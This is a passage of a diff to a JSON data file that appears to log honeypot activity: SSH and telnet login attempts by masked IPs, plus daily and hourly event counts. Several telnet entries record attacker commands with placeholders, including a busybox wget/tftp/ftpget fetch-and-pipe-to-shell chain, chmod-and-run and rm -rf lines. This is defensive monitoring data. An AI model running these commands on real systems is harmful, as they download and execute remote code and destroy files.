+      "ip": "103.214.74.x",
+      "country": "JP",
+      "kind": "ssh.auth_attempt",
+      "username": "support",
+      "password": "",
+      "command": ""
+    },
+    {
+      "at": "2026-12-25T02:52:00Z",
       "ip": "2.57.121.x",
       "country": "GB",
       "kind": "ssh.auth_attempt",
@@ -1657,178 +1807,16 @@
       "command": ""
     },
     {
-      "at": "2026-12-24T22:45:00Z",
-      "ip": "2.57.121.x",
-      "country": "GB",
-      "kind": "ssh.auth_attempt",
-      "username": "admin",
-      "password": "",
-      "command": ""
-    },
-    {
-      "at": "2026-12-24T22:45:00Z",
-      "ip": "2.57.121.x",
-      "country": "GB",
-      "kind": "ssh.auth_attempt",
-      "username": "admin",
-      "password": "",
-      "command": ""
-    },
-    {
-      "at": "2026-12-24T22:45:00Z",
-      "ip": "2.57.121.x",
-      "country": "GB",
-      "kind": "ssh.auth_attempt",
-      "username": "admin",
-      "password": "",
-      "command": ""
-    },
-    {
-      "at": "2026-12-24T22:43:00Z",
-      "ip": "51.254.103.x",
-      "country": "FR",
-      "kind": "ssh.auth_attempt",
-      "username": "root",
-      "password": "",
-      "command": ""
-    },
-    {
-      "at": "2026-12-24T22:43:00Z",
-      "ip": "51.254.103.x",
-      "country": "FR",
-      "kind": "ssh.auth_attempt",
-      "username": "root",
-      "password": "",
-      "command": ""
-    },
-    {
-      "at": "2026-12-24T22:43:00Z",
-      "ip": "51.254.103.x",
-      "country": "FR",
-      "kind": "ssh.auth_attempt",
-      "username": "root",
-      "password": "",
-      "command": ""
-    },
-    {
-      "at": "2026-12-24T22:43:00Z",
-      "ip": "51.254.103.x",
-      "country": "FR",
-      "kind": "ssh.auth_attempt",
-      "username": "root",
-      "password": "",
-      "command": ""
-    },
-    {
-      "at": "2026-12-24T22:43:00Z",
-      "ip": "51.254.103.x",
-      "country": "FR",
-      "kind": "ssh.auth_attempt",
-      "username": "root",
-      "password": "",
-      "command": ""
-    },
-    {
-      "at": "2026-12-24T22:43:00Z",
-      "ip": "170.106.177.x",
-      "country": "US",
-      "kind": "ssh.auth_attempt",
-      "username": "root",
-      "password": "",
-      "command": ""
-    },
-    {
-      "at": "2026-12-24T22:43:00Z",
-      "ip": "170.106.177.x",
-      "country": "US",
-      "kind": "ssh.auth_attempt",
-      "username": "root",
-      "password": "",
-      "command": ""
-    },
-    {
-      "at": "2026-12-24T22:43:00Z",
-      "ip": "170.106.177.x",
-      "country": "US",
-      "kind": "ssh.auth_attempt",
-      "username": "root",
-      "password": "",
-      "command": ""
-    },
-    {
-      "at": "2026-12-24T22:43:00Z",
-      "ip": "170.106.177.x",
-      "country": "US",
-      "kind": "ssh.auth_attempt",
-      "username": "root",
-      "password": "",
-      "command": ""
-    },
-    {
-      "at": "2026-12-24T22:43:00Z",
-      "ip": "170.106.177.x",
-      "country": "US",
-      "kind": "ssh.auth_attempt",
-      "username": "root",
-      "password": "",
-      "command": ""
-    },
-    {
-      "at": "2026-12-24T22:42:00Z",
+      "at": "2026-12-25T02:48:00Z",
       "ip": "103.153.68.x",
       "country": "VN",
-      "kind": "telnet.auth_attempt",
-      "username": "root",
+      "kind": "telnet.command",
+      "username": "",
       "password": "",
-      "command": ""
+      "command": "busybox chmod 777 <file>; <program>; rm -rf <file>"
     },
     {
-      "at": "2026-12-24T22:42:00Z",
-      "ip": "103.153.68.x",
-      "country": "VN",
-      "kind": "telnet.auth_attempt",
-      "username": "root",
-      "password": "",
-      "command": ""
-    },
-    {
-      "at": "2026-12-24T22:42:00Z",
-      "ip": "103.153.68.x",
-      "country": "VN",
-      "kind": "telnet.auth_attempt",
-      "username": "root",
-      "password": "",
-      "command": ""
-    },
-    {
-      "at": "2026-12-24T22:42:00Z",
-      "ip": "103.153.68.x",
-      "country": "VN",
-      "kind": "telnet.auth_attempt",
-      "username": "user",
-      "password": "user",
-      "command": ""
-    },
-    {
-      "at": "2026-12-24T22:42:00Z",
-      "ip": "103.153.68.x",
-      "country": "VN",
-      "kind": "telnet.auth_attempt",
-      "username": "admin",
-      "password": "password",
-      "command": ""
-    },
-    {
-      "at": "2026-12-24T22:42:00Z",
-      "ip": "103.153.68.x",
-      "country": "VN",
-      "kind": "telnet.auth_attempt",
-      "username": "root",
-      "password": "",
-      "command": ""
-    },
-    {
-      "at": "2026-12-24T22:42:00Z",
+      "at": "2026-12-25T02:48:00Z",
       "ip": "103.153.68.x",
       "country": "VN",
       "kind": "telnet.command",
@@ -1837,7 +1825,7 @@
       "command": "busybox echo -ne <text> >> <file>"
     },
     {
-      "at": "2026-12-24T22:42:00Z",
+      "at": "2026-12-25T02:48:00Z",
       "ip": "103.153.68.x",
       "country": "VN",
       "kind": "telnet.command",
@@ -1846,7 +1834,7 @@
       "command": "busybox echo -ne <text> >> <file>"
     },
     {
-      "at": "2026-12-24T22:42:00Z",
+      "at": "2026-12-25T02:48:00Z",
       "ip": "103.153.68.x",
       "country": "VN",
       "kind": "telnet.command",
@@ -1855,7 +1843,7 @@
       "command": "busybox echo -ne <text> >> <file>"
     },
     {
-      "at": "2026-12-24T22:42:00Z",
+      "at": "2026-12-25T02:48:00Z",
       "ip": "103.153.68.x",
       "country": "VN",
       "kind": "telnet.command",
@@ -1864,7 +1852,7 @@
       "command": "busybox echo -ne <text> >> <file>"
     },
     {
-      "at": "2026-12-24T22:42:00Z",
+      "at": "2026-12-25T02:48:00Z",
       "ip": "103.153.68.x",
       "country": "VN",
       "kind": "telnet.command",
@@ -1873,49 +1861,40 @@
       "command": "busybox echo -ne <text> >> <file>"
     },
     {
-      "at": "2026-12-24T22:42:00Z",
+      "at": "2026-12-25T02:48:00Z",
       "ip": "103.153.68.x",
       "country": "VN",
       "kind": "telnet.command",
       "username": "",
       "password": "",
-      "command": "busybox echo -ne <text> > <file>"
+      "command": "busybox echo -ne <text> >> <file>"
     },
     {
-      "at": "2026-12-24T22:42:00Z",
+      "at": "2026-12-25T02:48:00Z",
       "ip": "103.153.68.x",
       "country": "VN",
       "kind": "telnet.command",
       "username": "",
       "password": "",
-      "command": "busybox echo <text>"
+      "command": "busybox echo -ne <text> >> <file>"
     },
     {
-      "at": "2026-12-24T22:42:00Z",
+      "at": "2026-12-25T02:48:00Z",
       "ip": "103.153.68.x",
       "country": "VN",
       "kind": "telnet.command",
       "username": "",
       "password": "",
-      "command": "rm -rf <file>; rm -rf <file>"
+      "command": "busybox echo -ne <text> >> <file>"
     },
     {
-      "at": "2026-12-24T22:42:00Z",
+      "at": "2026-12-25T02:48:00Z",
       "ip": "103.153.68.x",
       "country": "VN",
       "kind": "telnet.command",
       "username": "",
       "password": "",
-      "command": "busybox wget <url> -O- | sh; busybox tftp -g <ip> -r <file> <text> | sh; busybox ftpget <ip> <file> && sh <file> ..."
-    },
-    {
-      "at": "2026-12-24T22:42:00Z",
-      "ip": "103.153.68.x",
-      "country": "VN",
-      "kind": "telnet.command",
-      "username": "",
-      "password": "",
-      "command": "> <path> && chmod 777 <path> && <program> && cd /root; rm <number>"
+      "command": "busybox echo -ne <text> >> <file>"
     }
   ],
   "truncated": {
@@ -1930,385 +1909,385 @@
   },
   "daily": [
     {
-      "at": "2026-11-25T22:46:04Z",
-      "count": 30199,
+      "at": "2026-11-26T03:00:18Z",
+      "count": 26082,
       "partial": false
     },
     {
-      "at": "2026-11-26T22:46:04Z",
-      "count": 26925,
+      "at": "2026-11-27T03:00:18Z",
+      "count": 23015,
       "partial": false
     },
     {
-      "at": "2026-11-27T22:46:04Z",
+      "at": "2026-11-28T03:00:18Z",
       "count": 0,
       "partial": false
     },
     {
-      "at": "2026-11-28T22:46:04Z",
-      "count": 0,
+      "at": "2026-11-29T03:00:18Z",
+      "count": 1799,
       "partial": false
     },
     {
-      "at": "2026-11-29T22:46:04Z",
-      "count": 23755,
+      "at": "2026-11-30T03:00:18Z",
+      "count": 26230,
       "partial": false
     },
     {
-      "at": "2026-11-30T22:46:04Z",
-      "count": 14130,
+      "at": "2026-12-01T03:00:18Z",
+      "count": 11605,
       "partial": false
     },
     {
-      "at": "2026-12-01T22:46:04Z",
-      "count": 15615,
+      "at": "2026-12-02T03:00:18Z",
+      "count": 15391,
       "partial": false
     },
     {
-      "at": "2026-12-02T22:46:04Z",
-      "count": 16392,
+      "at": "2026-12-03T03:00:18Z",
+      "count": 16805,
       "partial": false
     },
     {
-      "at": "2026-12-03T22:46:04Z",
-      "count": 10981,
+      "at": "2026-12-04T03:00:18Z",
+      "count": 10573,
       "partial": false
     },
     {
-      "at": "2026-12-04T22:46:04Z",
-      "count": 19992,
+      "at": "2026-12-05T03:00:18Z",
+      "count": 19947,
       "partial": false
     },
     {
-      "at": "2026-12-05T22:46:04Z",
-      "count": 24227,
+      "at": "2026-12-06T03:00:18Z",
+      "count": 24226,
       "partial": false
     },
     {
-      "at": "2026-12-06T22:46:04Z",
-      "count": 24314,
+      "at": "2026-12-07T03:00:18Z",
+      "count": 28759,
       "partial": false
     },
     {
-      "at": "2026-12-07T22:46:04Z",
-      "count": 20151,
+      "at": "2026-12-08T03:00:18Z",
+      "count": 16782,
       "partial": false
     },
     {
-      "at": "2026-12-08T22:46:04Z",
-      "count": 13453,
+      "at": "2026-12-09T03:00:18Z",
+      "count": 12377,
       "partial": false
     },
     {
-      "at": "2026-12-09T22:46:04Z",
-      "count": 21328,
+      "at": "2026-12-10T03:00:18Z",
+      "count": 41589,
       "partial": false
     },
     {
-      "at": "2026-12-10T22:46:04Z",
-      "count": 87138,
+      "at": "2026-12-11T03:00:18Z",
+      "count": 80830,
       "partial": false
     },
     {
-      "at": "2026-12-11T22:46:04Z",
-      "count": 94240,
+      "at": "2026-12-12T03:00:18Z",
+      "count": 92568,
       "partial": false
     },
     {
-      "at": "2026-12-12T22:46:04Z",
-      "count": 120958,
+      "at": "2026-12-13T03:00:18Z",
+      "count": 124432,
       "partial": false
     },
     {
-      "at": "2026-12-13T22:46:04Z",
-      "count": 99155,
+      "at": "2026-12-14T03:00:18Z",
+      "count": 97458,
       "partial": false
     },
     {
-      "at": "2026-12-14T22:46:04Z",
-      "count": 96723,
+      "at": "2026-12-15T03:00:18Z",
+      "count": 95466,
       "partial": false
     },
     {
-      "at": "2026-12-15T22:46:04Z",
-      "count": 112669,
+      "at": "2026-12-16T03:00:18Z",
+      "count": 117068,
       "partial": false
     },
     {
-      "at": "2026-12-16T22:46:04Z",
-      "count": 113343,
+      "at": "2026-12-17T03:00:18Z",
+      "count": 111218,
       "partial": false
     },
     {
-      "at": "2026-12-17T22:46:04Z",
-      "count": 131495,
+      "at": "2026-12-18T03:00:18Z",
+      "count": 139043,
       "partial": false
     },
     {
-      "at": "2026-12-18T22:46:04Z",
-      "count": 135489,
+      "at": "2026-12-19T03:00:18Z",
+      "count": 139630,
       "partial": false
     },
     {
-      "at": "2026-12-19T22:46:04Z",
-      "count": 137011,
+      "at": "2026-12-20T03:00:18Z",
+      "count": 123087,
       "partial": false
     },
     {
-      "at": "2026-12-20T22:46:04Z",
-      "count": 95918,
+      "at": "2026-12-21T03:00:18Z",
+      "count": 97353,
       "partial": false
     },
     {
-      "at": "2026-12-21T22:46:04Z",
-      "count": 98000,
+      "at": "2026-12-22T03:00:18Z",
+      "count": 96502,
       "partial": false
     },
     {
-      "at": "2026-12-22T22:46:04Z",
-      "count": 89854,
+      "at": "2026-12-23T03:00:18Z",
+      "count": 88678,
       "partial": false
     },
     {
-      "at": "2026-12-23T22:46:04Z",
-      "count": 87524,
+      "at": "2026-12-24T03:00:18Z",
+      "count": 87328,
       "partial": false
     }
   ],
   "hourly": [
     {
-      "at": "2026-12-22T23:46:04Z",
-      "count": 3071,
+      "at": "2026-12-23T04:00:18Z",
+      "count": 4039,
       "partial": false
     },
     {
-      "at": "2026-12-23T00:46:04Z",
-      "count": 2958,
+      "at": "2026-12-23T05:00:18Z",
+      "count": 3535,
       "partial": false
     },
     {
-      "at": "2026-12-23T01:46:04Z",
-      "count": 3888,
+      "at": "2026-12-23T06:00:18Z",
+      "count": 3366,
       "partial": false
     },
     {
-      "at": "2026-12-23T02:46:04Z",
-      "count": 3886,
+      "at": "2026-12-23T07:00:18Z",
+      "count": 3600,
       "partial": false
     },
     {
-      "at": "2026-12-23T03:46:04Z",
-      "count": 4015,
+      "at": "2026-12-23T08:00:18Z",
+      "count": 3460,
       "partial": false
     },
     {
-      "at": "2026-12-23T04:46:04Z",
-      "count": 3760,
+      "at": "2026-12-23T09:00:18Z",
+      "count": 3722,
       "partial": false
     },
     {
-      "at": "2026-12-23T05:46:04Z",
-      "count": 3484,
+      "at": "2026-12-23T10:00:18Z",
+      "count": 4169,
       "partial": false
     },
     {
-      "at": "2026-12-23T06:46:04Z",
-      "count": 3446,
+      "at": "2026-12-23T11:00:18Z",
+      "count": 4466,
       "partial": false
     },
     {
-      "at": "2026-12-23T07:46:04Z",
+      "at": "2026-12-23T12:00:18Z",
+      "count": 4020,
+      "partial": false
+    },
+    {
+      "at": "2026-12-23T13:00:18Z",
+      "count": 5567,
+      "partial": false
+    },
+    {
+      "at": "2026-12-23T14:00:18Z",
+      "count": 6104,
+      "partial": false
+    },
+    {
+      "at": "2026-12-23T15:00:18Z",
+      "count": 4851,
+      "partial": false
+    },
+    {
+      "at": "2026-12-23T16:00:18Z",
+      "count": 3451,
+      "partial": false
+    },
+    {
+      "at": "2026-12-23T17:00:18Z",
+      "count": 3076,
+      "partial": false
+    },
+    {
+      "at": "2026-12-23T18:00:18Z",
+      "count": 2558,
+      "partial": false
+    },
+    {
+      "at": "2026-12-23T19:00:18Z",
+      "count": 3398,
+      "partial": false
+    },
+    {
+      "at": "2026-12-23T20:00:18Z",
+      "count": 3111,
+      "partial": false
+    },
+    {
+      "at": "2026-12-23T21:00:18Z",
+      "count": 3691,
+      "partial": false
+    },
+    {
+      "at": "2026-12-23T22:00:18Z",
+      "count": 2413,
+      "partial": false
+    },
+    {
+      "at": "2026-12-23T23:00:18Z",
+      "count": 2631,
+      "partial": false
+    },
+    {
+      "at": "2026-12-24T00:00:18Z",
+      "count": 3796,
+      "partial": false
+    },
+    {
+      "at": "2026-12-24T01:00:18Z",
+      "count": 2972,
+      "partial": false
+    },
+    {
+      "at": "2026-12-24T02:00:18Z",
+      "count": 2909,
+      "partial": false
+    },
+    {
+      "at": "2026-12-24T03:00:18Z",
       "count": 3184,
       "partial": false
     },
     {
-      "at": "2026-12-23T08:46:04Z",
-      "count": 3706,
+      "at": "2026-12-24T04:00:18Z",
+      "count": 6274,
       "partial": false
     },
     {
-      "at": "2026-12-23T09:46:04Z",
-      "count": 4332,
+      "at": "2026-12-24T05:00:18Z",
+      "count": 6714,
       "partial": false
     },
     {
-      "at": "2026-12-23T10:46:04Z",
-      "count": 4005,
+      "at": "2026-12-24T06:00:18Z",
+      "count": 3869,
       "partial": false
     },
     {
-      "at": "2026-12-23T11:46:04Z",
-      "count": 4751,
+      "at": "2026-12-24T07:00:18Z",
+      "count": 3303,
       "partial": false
     },
     {
-      "at": "2026-12-23T12:46:04Z",
-      "count": 4282,
+      "at": "2026-12-24T08:00:18Z",
+      "count": 3189,
       "partial": false
     },
     {
-      "at": "2026-12-23T13:46:04Z",
-      "count": 7063,
+      "at": "2026-12-24T09:00:18Z",
+      "count": 3501,
       "partial": false
     },
     {
-      "at": "2026-12-23T14:46:04Z",
-      "count": 4771,
+      "at": "2026-12-24T10:00:18Z",
+      "count": 3056,
       "partial": false
     },
     {
-      "at": "2026-12-23T15:46:04Z",
-      "count": 3697,
+      "at": "2026-12-24T11:00:18Z",
+      "count": 2712,
       "partial": false
     },
     {
-      "at": "2026-12-23T16:46:04Z",
-      "count": 3017,
+      "at": "2026-12-24T12:00:18Z",
+      "count": 2962,
       "partial": false
     },
     {
-      "at": "2026-12-23T17:46:04Z",
-      "count": 2585,
+      "at": "2026-12-24T13:00:18Z",
+      "count": 2714,
       "partial": false
     },
     {
-      "at": "2026-12-23T18:46:04Z",
-      "count": 3312,
+      "at": "2026-12-24T14:00:18Z",
+      "count": 3354,
       "partial": false
     },
     {
-      "at": "2026-12-23T19:46:04Z",
-      "count": 3216,
+      "at": "2026-12-24T15:00:18Z",
+      "count": 2353,
       "partial": false
     },
     {
-      "at": "2026-12-23T20:46:04Z",
-      "count": 3363,
+      "at": "2026-12-24T16:00:18Z",
+      "count": 3726,
       "partial": false
     },
     {
-      "at": "2026-12-23T21:46:04Z",
-      "count": 2669,
+      "at": "2026-12-24T17:00:18Z",
+      "count": 3784,
       "partial": false
     },
     {
-      "at": "2026-12-23T22:46:04Z",
-      "count": 2589,
+      "at": "2026-12-24T18:00:18Z",
+      "count": 3033,
       "partial": false
     },
     {
-      "at": "2026-12-23T23:46:04Z",
-      "count": 3488,
+      "at": "2026-12-24T19:00:18Z",
+      "count": 4145,
       "partial": false
     },
     {
-      "at": "2026-12-24T00:46:04Z",
-      "count": 3275,
+      "at": "2026-12-24T20:00:18Z",
+      "count": 5841,
       "partial": false
     },
     {
-      "at": "2026-12-24T01:46:04Z",
-      "count": 2985,
+      "at": "2026-12-24T21:00:18Z",
+      "count": 4543,
       "partial": false
     },
     {
-      "at": "2026-12-24T02:46:04Z",
-      "count": 3234,
+      "at": "2026-12-24T22:00:18Z",
+      "count": 2749,
       "partial": false
     },
     {
-      "at": "2026-12-24T03:46:04Z",
-      "count": 5630,
+      "at": "2026-12-24T23:00:18Z",
+      "count": 3971,
       "partial": false
     },
     {
-      "at": "2026-12-24T04:46:04Z",
-      "count": 7041,
+      "at": "2026-12-25T00:00:18Z",
+      "count": 2877,
       "partial": false
     },
     {
-      "at": "2026-12-24T05:46:04Z",
-      "count": 4229,
+      "at": "2026-12-25T01:00:18Z",
+      "count": 2975,
       "partial": false
     },
     {
-      "at": "2026-12-24T06:46:04Z",
-      "count": 3249,
-      "partial": false
-    },
-    {
-      "at": "2026-12-24T07:46:04Z",
-      "count": 3210,
-      "partial": false
-    },
-    {
-      "at": "2026-12-24T08:46:04Z",
-      "count": 3732,
-      "partial": false
-    },
-    {
-      "at": "2026-12-24T09:46:04Z",
-      "count": 3084,
-      "partial": false
-    },
-    {
-      "at": "2026-12-24T10:46:04Z",
-      "count": 2433,
-      "partial": false
-    },
-    {
-      "at": "2026-12-24T11:46:04Z",
-      "count": 2907,
-      "partial": false
-    },
-    {
-      "at": "2026-12-24T12:46:04Z",
-      "count": 2852,
-      "partial": false
-    },
-    {
-      "at": "2026-12-24T13:46:04Z",
-      "count": 3120,
-      "partial": false
-    },
-    {
-      "at": "2026-12-24T14:46:04Z",
-      "count": 2820,
-      "partial": false
-    },
-    {
-      "at": "2026-12-24T15:46:04Z",
-      "count": 3706,
-      "partial": false
-    },
-    {
-      "at": "2026-12-24T16:46:04Z",
-      "count": 3151,
-      "partial": false
-    },
-    {
-      "at": "2026-12-24T17:46:04Z",
-      "count": 3528,
-      "partial": false
-    },
-    {
-      "at": "2026-12-24T18:46:04Z",
-      "count": 3125,
-      "partial": false
-    },
-    {
-      "at": "2026-12-24T19:46:04Z",
-      "count": 6143,
-      "partial": false
-    },
-    {
-      "at": "2026-12-24T20:46:04Z",
-      "count": 4661,
-      "partial": false
-    },
-    {
-      "at": "2026-12-24T21:46:04Z",
-      "count": 3332,
+      "at": "2026-12-25T02:00:18Z",
+      "count": 2499,
       "partial": false
     }
   ],
